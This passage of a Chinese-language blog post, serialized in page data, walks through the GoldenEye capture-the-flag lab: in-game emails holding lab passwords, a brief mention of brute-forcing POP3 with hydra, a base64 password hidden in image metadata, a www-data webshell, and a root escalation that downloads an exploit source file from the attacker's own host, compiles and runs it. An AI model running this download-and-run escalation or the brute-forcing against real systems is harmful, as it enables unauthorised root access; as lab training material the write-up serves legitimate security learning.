class=\"line\">\u003Cspan>        for &#x3C;natalya>; Tue, 10 Apr 1995 19:45:33 -0700 (PDT)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Message-Id: &#x3C;20180425024542.D5EDA454B1@ubuntu>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Date: Tue, 10 Apr 1995 19:45:33 -0700 (PDT)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>From: root@ubuntu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Natalya, please you need to stop breaking boris' codes. Also, you are GNO supervisor for training. I will email you once a student is designated to you.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Also, be cautious of possible network breaches. We have intel that GoldenEye is being sought after by a crime syndicate named Janus.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>.\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>Return-Path: &#x3C;root@ubuntu>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>X-Original-To: natalya\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Delivered-To: natalya@ubuntu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Received: from root (localhost [127.0.0.1])\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        by ubuntu (Postfix) with SMTP id 17C96454B1\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        for &#x3C;natalya>; Tue, 29 Apr 1995 20:19:42 -0700 (PDT)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Message-Id: &#x3C;20180425031956.17C96454B1@ubuntu>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Date: Tue, 29 Apr 1995 20:19:42 -0700 (PDT)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>From: root@ubuntu\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Ok Natalyn I have a new student for you. As this is a new system please let me or boris know if you see any config issues, especially is it's related to security...even if it's not, just enter it in under the guise of \"security\"...it'll get the change order escalated without much hassle :)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Ok, user creds are:\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>username: xenia\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>password: RCP90rulez!\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Boris verified her as a valid contractor so just create the account ok?\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>And if you didn't have the URL on outr internal Domain: severnaya-station.com/gnocertdir\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>**Make sure to edit your host file since you usually work remote off-network....\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Since you're a Linux user just point this servers IP to severnaya-station.com in /etc/hosts.\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118211658.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>username: xenia\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>password: RCP90rulez!\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118212131.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>hyrda pop3\u003C/p>\n\u003Cp>doak\ngoat\u003C/p>\n\u003Cp>email\nUsername — dr_doak &#x26; Password — 4England!\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118212629.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>└─$ exiftool for-007.jpg\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>ExifTool Version Number         : 13.00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Name                       : for-007.jpg\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Directory                       : .\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Size                       : 15 kB\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Modification Date/Time     : 2018:04:25 08:40:02+08:00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Access Date/Time           : 2024:11:18 21:27:37+08:00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Inode Change Date/Time     : 2024:11:18 21:27:37+08:00\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Permissions                : -rw-r--r--\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Type                       : JPEG\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>File Type Extension             : jpg\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>MIME Type                       : image/jpeg\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>JFIF Version                    : 1.01\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>X Resolution                    : 300\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Y Resolution                    : 300\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Exif Byte Order                 : Big-endian (Motorola, MM)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Image Description               : eFdpbnRlcjE5OTV4IQ==\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Make                            : GoldenEye\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Resolution Unit                 : inches\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Software                        : linux\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Artist                          : For James\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Y Cb Cr Positioning             : Centered\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Exif Version                    : 0231\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Components Configuration        : Y, Cb, Cr, -\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>User Comment                    : For 007\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Flashpix Version                : 0100\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Image Width                     : 313\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Image Height                    : 212\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Encoding Process                : Baseline DCT, Huffman coding\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Bits Per Sample                 : 8\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Color Components                : 3\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Y Cb Cr Sub Sampling            : YCbCr4:4:4 (1 1)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Image Size                      : 313x212\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Megapixels                      : 0.066\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>┌──(kali㉿LeoBook)-[~/seclab]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>└─$ echo \"eFdpbnRlcjE5OTV4IQ==\"|base64 -d\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>xWinter1995x!\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118213042.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118213448.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"漏洞利用\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#漏洞利用\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>漏洞利用\u003C/h2>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118215501.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241118215517.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"webshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#webshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>webshell\u003C/h2>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>$ id\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>id\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uid=33(www-data) gid=33(www-data) groups=33(www-data)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>$\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"usershell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#usershell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>usershell\u003C/h2>\n\u003Ch2 id=\"rootshell\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#rootshell\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>rootshell\u003C/h2>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>www-data@ubuntu:/tmp$ wget 10.17.5.121:8888/cc.c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>--2024-11-18 06:13:27--  http://10.17.5.121:8888/cc.c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Connecting to 10.17.5.121:8888... connected.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>HTTP request sent, awaiting response... 200 OK\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Length: 5120 (5.0K) [text/x-csrc]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>Saving to: 'cc.c'\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>100%[==========================================================================>] 5,120       --.-K/s   in 0s\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>2024-11-18 06:13:27 (29.3 MB/s) - 'cc.c' saved [5120/5120]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>www-data@ubuntu:/tmp$ cc cc.c -o c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>cc.c:94:1: warning: control may reach end of non-void function [-Wreturn-type]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>}\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>^\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>cc.c:106:12: warning: implicit declaration of function 'unshare' is invalid in C99 [-Wimplicit-function-declaration]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>        if(unshare(CLONE_NEWUSER) != 0)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>           ^\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>cc.c:111:17: warning: implicit declaration of function 'clone' is invalid in C99 [-Wimplicit-function-declaration]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>                clone(child_exec, child_stack + (1024*1024), clone_flags, NULL);\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>                ^\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>cc.c:117:13: warning: implicit declaration of function 'waitpid' is invalid in C99 [-Wimplicit-function-declaration]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>            waitpid(pid, &#x26;status, 0);\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>            ^\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>cc.c:127:5: warning: implicit declaration of function 'wait' is invalid in C99 [-Wimplicit-function-declaration]\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    wait(NULL);\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>    ^\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>5 warnings generated.\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>www-data@ubuntu:/tmp$ ./c\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>spawning threads\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>mount #1\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>mount #2\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>child threads done\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/etc/ld.so.preload created\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>creating shared library\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Cpre class=\"shiki shiki-themes github-light github-dark-dimmed\" style=\"--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e\" tabindex=\"0\">\u003Ccode class=\"language-text\">\u003Cspan class=\"line\">\u003Cspan>child threads done\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>/etc/ld.so.preload created\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>creating shared library\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># id\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan>uid=0(root) gid=0(root) groups=0(root),33(www-data)\u003C/span>\u003C/span>\n\u003Cspan class=\"line\">\u003Cspan># find / -name *flag* 2>/dev/null\u003C/span>\u003C/span>\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#知识点回顾\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>知识点回顾\u003C/h2>\n\u003Ch2 id=\"总结\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#总结\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>总结\u003C/h2>",headings:[{id:"题目描述",text:"题目描述",depth:2},{id:"基本信息",text:"基本信息",depth:2},{id:"信息搜集",text:"信息搜集",depth:2},{id:"端口扫描",text:"端口扫描",depth:3},{id:"路径枚举",text:"路径枚举",depth:3},{id:"漏洞发现",text:"漏洞发现",depth:2},{id:"pop命令",text:"pop命令",depth:2},{id:"漏洞利用",text:"漏洞利用",depth:2},{id:"webshell",text:"webshell",depth:2},{id:"usershell",text:"usershell",depth:2},{id:"rootshell",text:"rootshell",depth:2},{id:"知识点回顾",text:"知识点回顾",depth:2},{id:"总结",text:"总结",depth:2}],newerPost:{title:"未授权用户文件上传漏洞",url:"/posts/2024/%E6%9C%AA%E6%8E%88%E6%9D%83%E7%94%A8%E6%88%B7%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/"},olderPost:{title:"lantern",url:"/posts/2024/lantern/"}},uses:{params:["slug"]}}],
 							form: null,
 							error: null
 						});
